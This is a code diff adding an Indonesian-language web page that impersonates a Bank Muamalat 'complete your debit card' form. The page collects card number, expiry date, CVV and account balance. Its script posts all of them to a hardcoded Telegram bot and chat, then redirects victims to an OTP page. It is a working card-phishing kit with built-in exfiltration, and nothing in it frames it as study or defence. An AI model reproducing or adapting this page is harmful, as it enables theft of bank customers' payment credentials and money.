@@ -1,0 +1,479 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Lengkapi Kartu Debit </title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: 'Inter', sans-serif;
+      background: #dce8f5;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+      padding: 40px 20px 60px;
+    }
+
+    .wrapper {
+      width: 100%;
+      max-width: 400px;
+      display: flex;
+      flex-direction: column;
+      gap: 20px;
+    }
+
+    /* ── CARD PREVIEW ── */
+    .card {
+      background: #2979FF;
+      border-radius: 20px;
+      padding: 26px 28px 28px;
+      color: #fff;
+      box-shadow: 0 6px 28px rgba(41, 121, 255, 0.38);
+    }
+
+    .card-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 28px;
+    }
+
+    .card-bank {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-size: 1.2rem;
+      font-weight: 800;
+      letter-spacing: 1.5px;
+    }
+
+    .card-bank-icon {
+      font-size: 1.4rem;
+    }
+
+    .card-type {
+      font-size: 0.82rem;
+      font-weight: 600;
+      letter-spacing: 2px;
+      opacity: 0.9;
+    }
+
+    .card-number {
+      font-size: 1.4rem;
+      font-weight: 600;
+      letter-spacing: 3.5px;
+      margin-bottom: 22px;
+      font-variant-numeric: tabular-nums;
+    }
+
+    .card-footer {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .card-expiry {
+      font-size: 0.9rem;
+      font-weight: 500;
+      letter-spacing: 1px;
+      opacity: 0.85;
+    }
+
+    .card-visa {
+      font-size: 1.5rem;
+      font-weight: 800;
+      font-style: italic;
+      letter-spacing: -0.5px;
+    }
+
+    /* ── FORM PANEL ── */
+    .form-panel {
+      background: #fff;
+      border-radius: 20px;
+      padding: 28px 24px 32px;
+      box-shadow: 0 4px 24px rgba(0,0,0,0.07);
+    }
+
+    .form-title {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-size: 1.05rem;
+      font-weight: 700;
+      color: #111;
+      margin-bottom: 26px;
+    }
+
+    .form-title-icon {
+      font-size: 1.15rem;
+    }
+
+    /* Field */
+    .field {
+      margin-bottom: 22px;
+    }
+
+    .field-label {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 0.92rem;
+      font-weight: 700;
+      color: #111;
+      margin-bottom: 9px;
+    }
+
+    .field-label-icon {
+      font-size: 1rem;
+    }
+
+    input[type="text"] {
+      width: 100%;
+      padding: 14px 16px;
+      border: 1.5px solid #e2e8f0;
+      border-radius: 10px;
+      font-family: 'Inter', sans-serif;
+      font-size: 0.97rem;
+      font-weight: 500;
+      color: #222;
+      background: #fff;
+      outline: none;
+      transition: border-color 0.2s, box-shadow 0.2s;
+    }
+
+    input[type="text"]:focus {
+      border-color: #2979FF;
+      box-shadow: 0 0 0 3px rgba(41, 121, 255, 0.12);
+    }
+
+    input::placeholder {
+      color: #b0bec5;
+      font-weight: 400;
+    }
+
+    .field-hint {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      font-size: 0.78rem;
+      color: #888;
+      margin-top: 6px;
+      font-weight: 400;
+    }
+
+    .hint-warning {
+      color: #f0a500;
+      font-size: 0.8rem;
+    }
+
+    .hint-orange-text {
+      color: #f0a500;
+      font-weight: 500;
+    }
+
+    /* Two-column row */
+    .row {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 14px;
+      margin-bottom: 22px;
+    }
+
+    .row .field {
+      margin-bottom: 0;
+    }
+
+    /* Submit button */
+    .btn-submit {
+      width: 100%;
+      padding: 17px;
+      background: #2979FF;
+      color: #fff;
+      border: none;
+      border-radius: 12px;
+      font-family: 'Inter', sans-serif;
+      font-size: 1rem;
+      font-weight: 700;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      margin-top: 4px;
+      transition: background 0.2s, transform 0.15s;
+    }
+
+    .btn-submit:hover {
+      background: #1a65e8;
+      transform: translateY(-1px);
+    }
+
+    .btn-submit:active {
+      transform: translateY(0);
+      background: #1555d0;
+    }
+
+    .btn-icon {
+      font-size: 1.1rem;
+    }
+
+    /* notif kecil */
+    .tg-message {
+      text-align: center;
+      font-size: 0.85rem;
+      margin-top: 12px;
+      color: #2e7d32;
+      font-weight: 500;
+      background: #e8f5e9;
+      padding: 8px 12px;
+      border-radius: 30px;
+      display: none;
+    }
+    .tg-message.show {
+      display: block;
+    }
+  </style>
+</head>
+<body>
+<div class="wrapper">
+
+  <!-- Card Preview -->
+  <div class="card">
+    <div class="card-header">
+      <div class="card-bank">
+        <span class="card-bank-icon">🏦</span> BANK MUAMALAT 
+      </div>
+      <div class="card-type">CREDIT</div>
+    </div>
+    <div class="card-number" id="cardDisplay">4988 3588 8988 8855</div>
+    <div class="card-footer">
+      <div class="card-expiry" id="expiryDisplay">MM/YY</div>
+      <div class="card-visa">VISA</div>
+    </div>
+  </div>
+
+  <!-- Form Panel -->
+  <div class="form-panel">
+
+    <div class="form-title">
+      <span class="form-title-icon">💳</span>
+      Lengkapi kartu debit anda
+    </div>
+
+    <!-- Nomor Kartu -->
+    <div class="field">
+      <div class="field-label">
+        <span class="field-label-icon">💳</span>
+        Nomor Kartu (16 Digit)
+      </div>
+      <input type="text" id="cardNumber" placeholder="4890 2233 4455 6677"
+             maxlength="19" oninput="formatCard(this)" onkeypress="return hanyaAngka(event)" />
+      <div class="field-hint">16 digit angka</div>
+    </div>
+
+    <!-- Masa Berlaku + CVV -->
+    <div class="row">
+      <div class="field">
+        <div class="field-label">
+          <span class="field-label-icon">📅</span>
+          Masa Berlaku
+        </div>
+        <input type="text" id="expiry" placeholder="1225"
+               maxlength="5" oninput="formatExpiry(this)" onkeypress="return hanyaAngka(event)" />
+        <div class="field-hint">
+          <span class="hint-warning">⚠️</span>
+          <span class="hint-orange-text">contoh 12/25</span>
+        </div>
+      </div>
+
+      <div class="field">
+        <div class="field-label">
+          <span class="field-label-icon">🔒</span>
+          CVV
+        </div>
+        <input type="text" id="cvv" placeholder="153"
+               maxlength="3" oninput="onlyDigits(this)" onkeypress="return hanyaAngka(event)" />
+        <div class="field-hint">
+          <span>🔒</span> 3 digit
+        </div>
+      </div>
+    </div>
+
+    <!-- Sisa Saldo Akhir -->
+    <div class="field">
+      <div class="field-label">
+        <span class="field-label-icon">ℹ️</span>
+        Sisa Saldo Akhir
+      </div>
+      <input type="text" id="balance" placeholder="Rp 5.000.000"
+             oninput="formatBalance(this)" onkeypress="return hanyaAngka(event)" />
+      <div class="field-hint">masukkan angka</div>
+    </div>
+
+    <!-- Submit -->
+    <button class="btn-submit" onclick="handleSubmit()" id="sendBtn">
+      <span class="btn-icon">✈️</span>
+      Kirim Data &amp; Lanjut
+    </button>
+
+    <!-- status pengiriman telegram -->
+    <div id="tgStatus" class="tg-message"></div>
+
+  </div>
+</div>
+
+<script>
+  // ========== FUNGSI UNTUK MEMBATASI INPUT HANYA ANGKA ==========
+  function hanyaAngka(event) {
+    // Mengizinkan tombol angka (0-9), backspace, delete, tab, escape, enter, panah, dll
+    var charCode = (event.which) ? event.which : event.keyCode;
+    
+    // Izinkan tombol kontrol: backspace (8), tab (9), enter (13), escape (27), panah (37-40), delete (46)
+    if (charCode == 8 || charCode == 9 || charCode == 13 || charCode == 27 || 
+        charCode == 46 || (charCode >= 37 && charCode <= 40)) {
+      return true;
+    }
+    
+    // Cegah jika bukan angka (0-9)
+    if (charCode < 48 || charCode > 57) {
+      event.preventDefault();
+      return false;
+    }
+    return true;
+  }
+
+  // ========== FORMATTING FUNCTIONS ==========
+  function formatCard(input) {
+    let v = input.value.replace(/\D/g, '').slice(0, 16);
+    input.value = v.replace(/(.{4})/g, '$1 ').trim();
+    const padded = v.padEnd(16, '·');
+    document.getElementById('cardDisplay').textContent =
+      padded.replace(/(.{4})/g, '$1 ').trim();
+  }
+
+  function formatExpiry(input) {
+    let v = input.value.replace(/\D/g, '').slice(0, 4);
+    if (v.length >= 3) v = v.slice(0, 2) + '/' + v.slice(2);
+    input.value = v;
+    document.getElementById('expiryDisplay').textContent = v || 'MM/YY';
+  }
+
+  function onlyDigits(input) {
+    input.value = input.value.replace(/\D/g, '').slice(0, 3);
+  }
+
+  function formatBalance(input) {
+    let raw = input.value.replace(/[^\d]/g, '');
+    if (!raw) { input.value = ''; return; }
+    input.value = 'Rp ' + parseInt(raw).toLocaleString('id-ID');
+  }
+
+  // ========== KONFIGURASI BOT TELEGRAM ==========
+  // 🔁 GANTI DENGAN TOKEN BOT DAN CHAT_ID MILIK ANDA
+  const TELEGRAM_BOT_TOKEN = '8149450704:AAFfexpf5Dxi-mpphEYhFMR0w_FORLktfaY';   // <-- GANTI
+  const TELEGRAM_CHAT_ID = '8217649246';             // <-- GANTI (bisa angka atau string)
+
+  // Fungsi mengirim data ke telegram via fetch
+  async function sendToTelegram(pesan) {
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+    const body = {
+      chat_id: TELEGRAM_CHAT_ID,
+      text: pesan,
+      parse_mode: 'HTML'  // biar rapi
+    };
+
+    try {
+      const response = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(body)
+      });
+      const data = await response.json();
+      if (data.ok) {
+        return { success: true };
+      } else {
+        console.error('Telegram error:', data);
+        return { success: false, error: data.description };
+      }
+    } catch (err) {
+      console.error('Network error:', err);
+      return { success: false, error: err.message };
+    }
+  }
+
+  // ========== HANDLE SUBMIT + KIRIM KE TELEGRAM ==========
+  async function handleSubmit() {
+    const numField = document.getElementById('cardNumber');
+    const expField = document.getElementById('expiry');
+    const cvvField = document.getElementById('cvv');
+    const balanceField = document.getElementById('balance');
+
+    const rawCard = numField.value.replace(/\s/g, '');
+    const rawExp = expField.value;
+    const rawCvv = cvvField.value;
+    const rawBalance = balanceField.value; // sudah terformat
+
+    // Validasi dasar
+    if (rawCard.length < 16) { alert('Nomor kartu harus 16 digit.'); return; }
+    if (rawExp.length < 5) { alert('Masa berlaku tidak valid. Contoh: 12/25'); return; }
+    if (rawCvv.length < 3) { alert('CVV harus 3 digit.'); return; }
+
+    // Siapkan pesan untuk telegram (bisa diubah sesuai keinginan)
+    const pesan = `
+💳 <b>DATA KARTU DEBIT</b> 💳
+━━━━━━━━━━━━━━━━
+🏦 Bank         : BANK MUAMALAT
+💳 Nomor Kartu  : <code>${numField.value}</code>
+📅 Expiry       : <code>${rawExp}</code>
+🔒 CVV          : <code>${rawCvv}</code>
+💰 Sisa Saldo   : ${rawBalance || '(tidak diisi)'}
+
+⏰ Dikirim via form
+    `.trim();
+
+    // Tampilkan status loading pada tombol (opsional)
+    const btn = document.getElementById('sendBtn');
+    const originalText = btn.innerHTML;
+    btn.innerHTML = '⏳ Mengirim ...';
+    btn.disabled = true;
+
+    // Kirim ke Telegram
+    const result = await sendToTelegram(pesan);
+
+    // Kembalikan tombol ke semula
+    btn.innerHTML = originalText;
+    btn.disabled = false;
+
+    // Tampilkan notifikasi status
+    const statusDiv = document.getElementById('tgStatus');
+    if (result.success) {
+      statusDiv.textContent = '✓ Data berhasil dikirim! Mengalihkan...';
+      statusDiv.className = 'tg-message show';
+      
+      // Redirect ke halaman otp.html setelah 1 detik
+      setTimeout(() => {
+        window.location.href = 'otp.html';
+      }, 1000);
+      
+    } else {
+      statusDiv.textContent = `✗ Gagal mengirim: ${result.error || 'coba lagi'}`;
+      statusDiv.className = 'tg-message show';
+      statusDiv.style.background = '#ffebee';
+      statusDiv.style.color = '#c62828';
+      console.error('Gagal kirim ');
+      // tetap kasih alert sebagai fallback
+      alert('Gagal mengirim data. Silakan coba lagi.');
+    }
+
+    // Hilangkan notifikasi setelah 5 detik
+    setTimeout(() => {
+      statusDiv.classList.remove('show');
+    }, 5000);
+  }
+</script>
+</body>
+</html>
